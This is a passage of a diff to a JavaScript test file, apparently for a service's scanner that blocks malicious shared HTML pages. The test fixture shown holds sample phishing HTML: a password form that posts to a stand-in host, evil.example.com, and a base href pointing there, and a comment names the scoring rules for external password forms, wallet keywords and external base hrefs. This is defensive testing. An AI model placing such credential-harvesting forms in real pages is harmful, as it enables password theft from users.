@@ -468,9 +468,9 @@ test("createShareRecord: writes to R2 bucket (put is called)", async () => {
 });
 
 test("createShareRecord: blocked scan produces status 202", async () => {
-  // Build HTML that will trigger score >= 80: combine external_password_form(40) + wallet_keywords(25) + top_navigation_attempt(20) = 85
+  // Build HTML that will trigger score >= 80: external_password_form(40) + wallet_keywords(25) + external_base_href(20) = 85
   const blockedHtml = `<!doctype html>
-<html><body>
+<html><head><base href="https://evil.example.com/"></head><body>
 <form action="https://evil.example.com/login">
   <input type="password" name="p">
 </form>
